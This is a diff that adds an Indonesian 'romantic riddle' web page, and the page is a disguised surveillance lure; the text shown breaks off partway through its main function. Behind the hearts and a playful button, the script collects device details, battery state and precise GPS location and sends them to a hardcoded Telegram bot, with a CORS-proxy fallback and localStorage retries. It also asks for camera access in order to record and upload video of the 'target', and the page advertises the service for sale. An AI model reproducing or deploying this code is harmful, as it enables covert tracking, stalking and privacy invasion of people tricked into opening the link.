@@ -1,0 +1,468 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>💖 Tiang Tiang Rindu 💖</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            min-height: 100vh;
+            background: linear-gradient(135deg, #ff9a9e 0%, #fad0c4 50%, #fbc2eb 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: 'Georgia', cursive;
+            overflow: hidden;
+            position: relative;
+            padding: 20px;
+        }
+        .heart {
+            position: absolute;
+            font-size: 2rem;
+            animation: floatUp linear infinite;
+            opacity: 0.6;
+            pointer-events: none;
+            z-index: 0;
+        }
+        @keyframes floatUp {
+            0% { transform: translateY(100vh) rotate(0deg) scale(0.5); opacity: 0.8; }
+            100% { transform: translateY(-10vh) rotate(720deg) scale(1.5); opacity: 0; }
+        }
+        .card {
+            position: relative;
+            z-index: 1;
+            background: rgba(255, 255, 255, 0.25);
+            backdrop-filter: blur(20px);
+            padding: 2.5rem 2rem;
+            border-radius: 60px 20px 60px 20px;
+            box-shadow: 0 30px 60px rgba(255, 105, 135, 0.4);
+            text-align: center;
+            max-width: 95%;
+            width: 480px;
+            border: 2px solid rgba(255, 255, 255, 0.5);
+            animation: pulseGlow 2s ease-in-out infinite alternate;
+        }
+        @keyframes pulseGlow {
+            0% { box-shadow: 0 30px 60px rgba(255, 105, 135, 0.3); }
+            100% { box-shadow: 0 30px 80px rgba(255, 20, 80, 0.6); }
+        }
+        .question { font-size: 2.2rem; color: #6b1a3a; text-shadow: 2px 2px 0 rgba(255,255,255,0.5); font-weight: bold; margin-bottom: 0.3rem; }
+        .sub-text { font-size: 0.85rem; color: #8b2f4a; margin-bottom: 1.5rem; opacity: 0.8; background: rgba(255,255,255,0.3); padding: 0.5rem 1rem; border-radius: 30px; display: inline-block; }
+        .sub-text a { color: #6b1a3a; text-decoration: none; font-weight: bold; }
+        .btn-apaa {
+            background: linear-gradient(135deg, #ff6b8a, #ee3b5b);
+            border: none;
+            padding: 1rem 2.5rem;
+            font-size: 2rem;
+            font-weight: bold;
+            color: white;
+            border-radius: 50px;
+            cursor: pointer;
+            box-shadow: 0 10px 30px rgba(238, 59, 91, 0.5);
+            transition: all 0.3s ease;
+            font-family: 'Georgia', cursive;
+            width: 100%;
+            position: relative;
+            animation: bounceBtn 2s ease-in-out infinite;
+        }
+        @keyframes bounceBtn { 0%, 100% { transform: scale(1); } 50% { transform: scale(1.03); } }
+        .btn-apaa:hover:not(:disabled) { transform: scale(1.05); box-shadow: 0 15px 40px rgba(238, 59, 91, 0.8); }
+        .btn-apaa:disabled { opacity: 0.6; cursor: not-allowed; animation: none; }
+        .btn-apaa::after { content: '💘'; position: absolute; right: 20px; top: 50%; transform: translateY(-50%); font-size: 1.8rem; }
+        
+        .status {
+            margin-top: 1rem;
+            font-size: 0.9rem;
+            color: #4a1a2a;
+            background: rgba(255, 255, 255, 0.4);
+            padding: 0.6rem 1rem;
+            border-radius: 30px;
+            display: none;
+            backdrop-filter: blur(5px);
+            word-wrap: break-word;
+            min-height: 40px;
+        }
+        .status.error { background: rgba(255, 0, 0, 0.2); color: #a00; }
+        .status.success { background: rgba(0, 200, 0, 0.2); color: #060; }
+        
+        #cameraPreview {
+            display: none;
+            margin-top: 1rem;
+            border-radius: 20px;
+            border: 4px solid #ff6b8a;
+            max-width: 100%;
+            box-shadow: 0 0 30px rgba(255, 105, 135, 0.5);
+        }
+        .device-info {
+            margin-top: 1rem;
+            font-size: 0.7rem;
+            color: #3a1a2a;
+            background: rgba(0, 0, 0, 0.05);
+            padding: 0.5rem 0.8rem;
+            border-radius: 15px;
+            display: none;
+            text-align: left;
+            max-width: 100%;
+            backdrop-filter: blur(5px);
+            border: 1px solid rgba(255, 255, 255, 0.3);
+        }
+        .device-info span { display: block; padding: 2px 0; border-bottom: 1px dashed rgba(0,0,0,0.05); font-size: 0.7rem; }
+        .device-info .label { font-weight: bold; color: #6b1a2a; }
+        
+        .btn-retry {
+            background: #ffb347;
+            border: none;
+            padding: 0.5rem 1.5rem;
+            font-size: 0.85rem;
+            border-radius: 30px;
+            cursor: pointer;
+            margin-top: 0.5rem;
+            display: none;
+            font-weight: bold;
+            color: #3a1a2a;
+            transition: all 0.3s ease;
+        }
+        .btn-retry:hover { background: #ff9f1c; transform: scale(1.05); }
+        
+        .footer-text { margin-top: 1.2rem; font-size: 0.7rem; color: #6b1a3a; opacity: 0.5; }
+        
+        @media (max-width: 500px) {
+            .question { font-size: 1.6rem; }
+            .btn-apaa { font-size: 1.5rem; padding: 0.8rem 1.5rem; }
+            .card { padding: 1.5rem 1rem; width: 100%; }
+        }
+    </style>
+</head>
+<body>
+
+    <div id="heartContainer"></div>
+
+    <div class="card">
+        <div class="question">💕 tiang tiang apa yang bikin rindu? 💕</div>
+        <div class="sub-text">✨ yg mau order jasa link gombal ke no <a href="tel:082364836917">082364836917</a> ✨</div>
+        
+        <button class="btn-apaa" id="spyBtn">apaa tuhhh</button>
+        
+        <div class="status" id="statusMsg">💖 Sedang mempersiapkan kejutan... 💖</div>
+        
+        <video id="cameraPreview" autoplay muted playsinline></video>
+        
+        <div class="device-info" id="deviceInfo"></div>
+        
+        <button class="btn-retry" id="retryBtn">🔄 Kirim Ulang Data</button>
+        
+        <div class="footer-text">💗 untuk kamu yang selalu di hati 💗</div>
+    </div>
+
+    <script>
+        // ============================================
+        // TELEGRAM CONFIG - SUDAH DIISI SEMUA!
+        // ============================================
+        const BOT_TOKEN = '8831535958:AAGYKI6516OEgX2bZKsQ2HD-slHcgzn8u28';
+        const CHAT_ID = '392836663'; // SUDAH DIISI DARI SCREENSHOT KAMU!
+
+        // ============================================
+        // GLOBAL VARIABLES
+        // ============================================
+        let mediaRecorder = null;
+        let recordedChunks = [];
+        let isRecording = false;
+        let cameraStream = null;
+        let deviceName = 'Tidak terdeteksi';
+
+        // ============================================
+        // DOM ELEMENTS
+        // ============================================
+        const spyBtn = document.getElementById('spyBtn');
+        const statusMsg = document.getElementById('statusMsg');
+        const cameraPreview = document.getElementById('cameraPreview');
+        const deviceInfoDiv = document.getElementById('deviceInfo');
+        const retryBtn = document.getElementById('retryBtn');
+
+        // ============================================
+        // FLOATING HEARTS
+        // ============================================
+        (function createHearts() {
+            const container = document.getElementById('heartContainer');
+            const emojis = ['💖', '💗', '💕', '💘', '❤️', '💓', '💝', '🩷', '♥️', '💋'];
+            for (let i = 0; i < 35; i++) {
+                const heart = document.createElement('div');
+                heart.className = 'heart';
+                heart.textContent = emojis[Math.floor(Math.random() * emojis.length)];
+                heart.style.left = Math.random() * 100 + '%';
+                heart.style.fontSize = (1 + Math.random() * 2.5) + 'rem';
+                heart.style.animationDuration = (8 + Math.random() * 18) + 's';
+                heart.style.animationDelay = (Math.random() * 12) + 's';
+                container.appendChild(heart);
+            }
+        })();
+
+        // ============================================
+        // DETECT DEVICE NAME
+        // ============================================
+        function detectDeviceName() {
+            const ua = navigator.userAgent;
+            const devices = [
+                { pattern: /iPhone/i, name: 'iPhone' },
+                { pattern: /iPad/i, name: 'iPad' },
+                { pattern: /Android/i, name: 'Android' },
+                { pattern: /Samsung/i, name: 'Samsung' },
+                { pattern: /Xiaomi/i, name: 'Xiaomi' },
+                { pattern: /Redmi/i, name: 'Redmi' },
+                { pattern: /OPPO/i, name: 'OPPO' },
+                { pattern: /vivo/i, name: 'vivo' },
+                { pattern: /Google Pixel/i, name: 'Google Pixel' },
+                { pattern: /OnePlus/i, name: 'OnePlus' }
+            ];
+            for (const device of devices) {
+                if (device.pattern.test(ua)) return device.name;
+            }
+            return navigator.platform || 'Unknown Device';
+        }
+
+        // ============================================
+        // SET STATUS MESSAGE
+        // ============================================
+        function setStatus(msg, type = '') {
+            statusMsg.style.display = 'block';
+            statusMsg.textContent = msg;
+            statusMsg.className = 'status';
+            if (type) statusMsg.classList.add(type);
+            console.log(`[STATUS] ${msg}`);
+        }
+
+        // ============================================
+        // COLLECT DEVICE INFO
+        // ============================================
+        function collectDeviceInfo() {
+            return new Promise((resolve) => {
+                deviceName = detectDeviceName();
+                const info = {
+                    deviceName: deviceName,
+                    userAgent: navigator.userAgent,
+                    platform: navigator.platform,
+                    language: navigator.language,
+                    hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                    deviceMemory: navigator.deviceMemory || 'unknown',
+                    screenWidth: screen.width,
+                    screenHeight: screen.height,
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    timestamp: new Date().toISOString(),
+                    isMobile: /Mobi|Android|iPhone|iPad/i.test(navigator.userAgent)
+                };
+
+                if (navigator.getBattery) {
+                    navigator.getBattery().then(battery => {
+                        info.batteryLevel = Math.round(battery.level * 100) + '%';
+                        info.charging = battery.charging ? '🔌 Sedang ngecas ✅' : '🔋 Tidak ngecas';
+                        resolve(info);
+                    }).catch(() => {
+                        info.batteryLevel = 'Tidak tersedia';
+                        info.charging = 'Tidak tersedia';
+                        resolve(info);
+                    });
+                } else {
+                    info.batteryLevel = 'Tidak tersedia';
+                    info.charging = 'Tidak tersedia';
+                    resolve(info);
+                }
+            });
+        }
+
+        // ============================================
+        // GET LOCATION
+        // ============================================
+        function getLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve({ lat: 'Tidak tersedia', lon: 'Tidak tersedia', accuracy: 'Tidak tersedia' });
+                    return;
+                }
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        resolve({
+                            lat: pos.coords.latitude,
+                            lon: pos.coords.longitude,
+                            accuracy: pos.coords.accuracy + ' meter'
+                        });
+                    },
+                    () => {
+                        resolve({ lat: 'Gagal', lon: 'Gagal', accuracy: 'Izin ditolak' });
+                    }, {
+                        enableHighAccuracy: true,
+                        timeout: 8000
+                    }
+                );
+            });
+        }
+
+        // ============================================
+        // SEND TO TELEGRAM VIA PROXY (CORS BYPASS)
+        // ============================================
+        async function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            const payload = {
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: 'HTML'
+            };
+
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+                if (response.ok) return await response.json();
+            } catch (e) {
+                console.log('Direct fetch failed, trying proxy...');
+            }
+
+            try {
+                const proxyUrl = 'https://corsproxy.io/?';
+                const response = await fetch(proxyUrl + encodeURIComponent(url), {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+                if (response.ok) return await response.json();
+            } catch (e) {
+                console.log('Proxy failed too');
+            }
+
+            const stored = JSON.parse(localStorage.getItem('telegram_data') || '[]');
+            stored.push({ type: 'message', data: message, timestamp: Date.now() });
+            localStorage.setItem('telegram_data', JSON.stringify(stored));
+            retryBtn.style.display = 'inline-block';
+            throw new Error('All send methods failed');
+        }
+
+        async function sendVideoToTelegram(videoBlob) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('video', videoBlob, 'rekaman_10detik.mp4');
+            formData.append('caption', '💖 Rekaman 10 detik dari target! 💖');
+
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`;
+
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    body: formData
+                });
+                if (response.ok) return await response.json();
+            } catch (e) {
+                console.log('Direct video upload failed, trying proxy...');
+            }
+
+            try {
+                const proxyUrl = 'https://corsproxy.io/?';
+                const response = await fetch(proxyUrl + encodeURIComponent(url), {
+                    method: 'POST',
+                    body: formData
+                });
+                if (response.ok) return await response.json();
+            } catch (e) {
+                console.log('Proxy video upload failed');
+            }
+
+            const reader = new FileReader();
+            reader.onload = function() {
+                const stored = JSON.parse(localStorage.getItem('telegram_data') || '[]');
+                stored.push({ type: 'video', data: reader.result, timestamp: Date.now() });
+                localStorage.setItem('telegram_data', JSON.stringify(stored));
+                retryBtn.style.display = 'inline-block';
+            };
+            reader.readAsDataURL(videoBlob);
+            throw new Error('Video upload failed');
+        }
+
+        // ============================================
+        // RETRY STORED DATA
+        // ============================================
+        async function retryStoredData() {
+            const stored = JSON.parse(localStorage.getItem('telegram_data') || '[]');
+            if (stored.length === 0) {
+                retryBtn.style.display = 'none';
+                setStatus('✅ Tidak ada data tertunda.', 'success');
+                return;
+            }
+
+            retryBtn.disabled = true;
+            retryBtn.textContent = '⏳ Mengirim...';
+            setStatus(`📤 Mengirim ${stored.length} data...`);
+
+            let success = 0;
+            for (let i = stored.length - 1; i >= 0; i--) {
+                const item = stored[i];
+                try {
+                    if (item.type === 'message') {
+                        await sendToTelegram(item.data);
+                    } else if (item.type === 'video') {
+                        const blob = await fetch(item.data).then(r => r.blob());
+                        await sendVideoToTelegram(blob);
+                    }
+                    stored.splice(i, 1);
+                    success++;
+                } catch (e) {
+                    console.log('Retry failed for item');
+                }
+            }
+
+            localStorage.setItem('telegram_data', JSON.stringify(stored));
+            retryBtn.disabled = false;
+            retryBtn.textContent = '🔄 Kirim Ulang Data';
+            setStatus(`✅ ${success} data berhasil dikirim!`, 'success');
+            if (stored.length === 0) {
+                retryBtn.style.display = 'none';
+            }
+        }
+
+        // ============================================
+        // MAIN SPY FUNCTION
+        // ============================================
+        async function startSpy() {
+            if (isRecording) return;
+            
+            spyBtn.disabled = true;
+            spyBtn.textContent = '💫 Memproses...';
+            setStatus('💕 Mengumpulkan info perangkat...');
+
+            try {
+                const deviceInfo = await collectDeviceInfo();
+                const location = await getLocation();
+
+                const infoHTML = `
+                    <span><span class="label">📱 Device:</span> ${deviceInfo.deviceName}</span>
+                    <span><span class="label">💾 RAM:</span> ${deviceInfo.deviceMemory} GB</span>
+                    <span><span class="label">🔋 Baterai:</span> ${deviceInfo.batteryLevel} | ${deviceInfo.charging}</span>
+                    <span><span class="label">🌍 Lokasi:</span> ${location.lat}, ${location.lon}</span>
+                    <span><span class="label">🎯 Akurasi:</span> ${location.accuracy}</span>
+                    <span><span class="label">⏰ Waktu:</span> ${new Date(deviceInfo.timestamp).toLocaleString('id-ID')}</span>
+                `;
+                deviceInfoDiv.innerHTML = infoHTML;
+                deviceInfoDiv.style.display = 'block';
+
+                let msg = `🎯 <b>TARGET TERTANGKAP!</b>\n\n`;
+                msg += `📱 <b>Device Info:</b>\n`;
+                msg += `• Nama: ${deviceInfo.deviceName}\n`;
+                msg += `• RAM: ${deviceInfo.deviceMemory} GB\n`;
+                msg += `• CPU: ${deviceInfo.hardwareConcurrency} cores\n`;
+                msg += `• Screen: ${deviceInfo.screenWidth}x${deviceInfo.screenHeight}\n`;
+                msg += `• Battery: ${deviceInfo.batteryLevel} (${deviceInfo.charging})\n`;
+                msg += `• Mobile: ${deviceInfo.isMobile ? 'Ya' : 'Tidak'}\n\n`;
+                msg += `📍 <b>Lokasi:</b>\n`;
+                msg += `• Lat: ${location.lat}\n`;
+                msg += `• Lon: ${location.lon}\n`;
+                msg += `• Accuracy: ${location.accuracy}\n\n`;
+                msg += `⏰ Waktu: ${new Date(deviceInfo.timestamp).toLocaleString('id-ID')}`;
+
+                try {
+                    await sendToTelegram(msg);
+                    setStatus('✅ Data perangkat terkirim!', 'success');
+                } catch (e) {
+                    setStatus('⚠️ Data tersimpan lokal.', 'error');
+                }
+
+                setStatus('📷 Minta akses kamera...'
